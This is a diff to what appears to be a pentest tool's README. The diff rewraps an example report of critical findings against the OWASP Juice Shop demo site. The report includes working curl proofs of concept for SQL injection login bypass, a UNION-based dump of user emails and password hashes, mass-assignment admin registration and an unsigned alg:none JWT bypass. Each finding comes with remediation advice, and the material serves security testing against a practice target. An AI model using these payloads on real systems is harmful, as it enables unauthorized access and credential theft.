@@ -109,7 +109,10 @@ Report example (cropped), obtained from the `/api/tasks/$TID/report` API:
 ### [CRITICAL] SQL Injection Authentication Bypass on /rest/user/login  (unverified, evidence grounded)
 Assets: endpoint:POST /rest/user/login, host:demo.owasp-juice.shop
 
-Authentication bypass via SQL injection in the email field of POST /rest/user/login. Payload `' OR 1=1--` (and `admin@juice-sh.op'--`) in the JSON `email` field causes the login query to match the first user (id 1, admin@juice-sh.op) and returns a valid signed admin JWT, granting full administrative access without valid credentials. PoC: `curl -s -X POST https://demo.owasp-juice.shop/rest/user/login -H 'Content-Type: application/json' -d '{"email":"'\\'' OR 1=1--","password":"x"}'` returns authentication.token and umail admin@juice-sh.op. The returned JWT also discloses the admin password hash. Remediation: use parameterized/ORM queries (Sequelize bind parameters) for authentication lookups; never concatenate user input into SQL; add generic error handling so distinct DB errors are not leaked.
+Authentication bypass via SQL injection in the email field of POST /rest/user/login. Payload `' OR 1=1--` (and `admin@juice-sh.op'--`) in the JSON `email`   
+field causes the login query to match the first user (id 1, admin@juice-sh.op) and returns a valid signed admin JWT, granting full administrative access   without valid credentials.  
+PoC: `curl -s -X POST https://demo.owasp-juice.shop/rest/user/login -H 'Content-Type: application/json' -d '{"email":"'\\'' OR 1=1--","password":"x"}'`   returns authentication.token and umail admin@juice-sh.op.  
+The returned JWT also discloses the admin password hash. Remediation: use parameterized/ORM queries (Sequelize bind parameters) for authentication lookups; never concatenate user input into SQL; add generic error handling so distinct DB errors are not leaked.
 
 Evidence (2/2 grounded in recorded tool output):
 > "body": "{\"authentication\":{\"token\":\"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3Ai
@@ -118,7 +121,9 @@ Evidence (2/2 grounded in recorded tool output):
 ### [CRITICAL] UNION-based SQL Injection in product search (q parameter) — full database read  (unverified, evidence grounded)
 Assets: host:demo.owasp-juice.shop
 
-The `q` parameter of GET /rest/products/search is concatenated into a SQLite query without sanitization. A crafted payload breaks out of the query and a UNION SELECT dumps the entire Users table (all 33 emails and MD5 password hashes), and the same technique can read any table. An error-based confirmation leaks the DB engine: payload `qwerty'))UNION SELECT 1,...,9--` yields HTTP 500 "SQLITE_ERROR: SELECTs to the left and right of UNION do not have the same number of result columns". Remediation: use parameterized queries / prepared statements for the search, validate the `q` parameter, disable verbose SQLite errors in production, and re-hash stored passwords with a slow algorithm (bcrypt/argon2).\n\nReproduction:\ncurl -s 'https://demo.owasp-juice.shop/rest/products/search?q=qwerty%27%29%29UNION%20SELECT%20id,email,password,4,5,6,7,8,9,10%20FROM%20Users--'
+The `q` parameter of GET /rest/products/search is concatenated into a SQLite query without sanitization. A crafted payload breaks out of the query and a   UNION SELECT dumps the entire Users table (all 33 emails and MD5 password hashes), and the same technique can read any table. An error-based confirmation   leaks the DB engine: payload `qwerty'))UNION SELECT 1,...,9--` yields HTTP 500 "SQLITE_ERROR: SELECTs to the left and right of UNION do not have the same   number of result columns". Remediation: use parameterized queries / prepared statements for the search, validate the `q` parameter, disable verbose SQLite  
+errors in production, and re-hash stored passwords with a slow algorithm (bcrypt/argon2).  
+\n\nReproduction:\ncurl -s 'https://demo.owasp-juice.shop/rest/products/search?q=qwerty%27%29%29UNION%20SELECT%20id,email,password,4,5,6,7,8,9,10%20FROM%20Users--'
 
 Evidence (4/4 grounded in recorded tool output):
 > SQLITE_ERROR: SELECTs to the left and right of UNION do not have the same number of result columns
@@ -131,7 +136,10 @@ Assets: user:massassign-admin-try, endpoint:POST /api/Users/
 
 Name: Privilege escalation via mass assignment on user registration (role=admin).
 
-Description: The POST /api/Users/ registration endpoint binds the entire client-supplied JSON object to the new User model without an allow-list (Sequelize mass-assignment). Supplying "role":"admin" (an admin-only attribute) causes the server to create a fully privileged admin account. The resulting account's JWT claims "role":"admin" and is authorized against admin-only endpoints such as GET /api/Users/ (which returns the whole user directory incl. deluxeTokens). Any anonymous visitor can therefore self-register as a global administrator, fully compromising the application.
+Description: The POST /api/Users/ registration endpoint binds the entire client-supplied JSON object to the new User model without an allow-list  
+(Sequelize mass-assignment). Supplying "role":"admin" (an admin-only attribute) causes the server to create a fully privileged admin account.  
+The resulting account's JWT claims "role":"admin" and is authorized against admin-only endpoints such as GET /api/Users/  
+(which returns the whole user directory incl. deluxeTokens). Any anonymous visitor can therefore self-register as a global administrator, fully compromising the application.
 
 PoC (reproducible):
 1) Create a privileged account:
@@ -149,7 +157,9 @@ The returned token's payload decodes to {"data":{...,"role":"admin",...},"bid":1
 curl -s https://demo.owasp-juice.shop/api/Users/ -H 'Authorization: Bearer <token-from-step-2>'
 Response: HTTP/1.1 200 OK returning every user record (id, email, role, deluxeToken, ...).
 
-Remediation: Never bind the raw request body to the persistence model. Explicitly allow-list the fields accepted at registration (email, password, passwordRepeat only) and set role/profileImage/isActive server-side. Enforce a server-side authorization check that only an existing admin may assign elevated roles, and validate/ignore any client-supplied role. Use DTO/whitelist (e.g. Sequelize `fields:` option) so unexpected properties are dropped.
+Remediation: Never bind the raw request body to the persistence model. Explicitly allow-list the fields accepted at registration (email, password, passwordRepeat only)  
+and set role/profileImage/isActive server-side. Enforce a server-side authorization check that only an existing admin may assign elevated roles, and  
+validate/ignore any client-supplied role. Use DTO/whitelist (e.g. Sequelize `fields:` option) so unexpected properties are dropped.
 
 Evidence (3/3 grounded in recorded tool output):
 > "role":"admin"
@@ -159,7 +169,8 @@ Evidence (3/3 grounded in recorded tool output):
 ### [CRITICAL] JWT alg:none signature bypass (CONFIRMED)  (unverified, evidence grounded)
 Assets: endpoint:GET /api/Users, host:demo.owasp-juice.shop
 
-finding_d2fe0da7ff CONFIRMED. The JWT verification accepts an unsigned "alg":"none" token, granting access to protected endpoints. PoC: curl -s https://demo.owasp-juice.shop/api/Users -H 'Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJub25lIn0.eyJkYXRhIjp7ImlkIjoxLCJlbWFpbCI6ImFkbWluQGp1aWNlLXNoLm9wIiwicm9sZSI6ImFkbWluIn19.' returns 200 + full user list; no token returns 401. Remediation: enforce an RS256-only algorithm allow-list and reject tokens with alg none or missing signatures.
+finding_d2fe0da7ff CONFIRMED. The JWT verification accepts an unsigned "alg":"none" token, granting access to protected endpoints.  
+PoC: curl -s https://demo.owasp-juice.shop/api/Users -H 'Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJub25lIn0.  eyJkYXRhIjp7ImlkIjoxLCJlbWFpbCI6ImFkbWluQGp1aWNlLXNoLm9wIiwicm9sZSI6ImFkbWluIn19.' returns 200 + full user list; no token returns 401. Remediation: enforce an RS256-only algorithm allow-list and reject tokens with alg none or missing signatures.
 
 Evidence (4/4 grounded in recorded tool output):
 > eyJ0eXAiOiJKV1QiLCJhbGciOiJub25lIn0
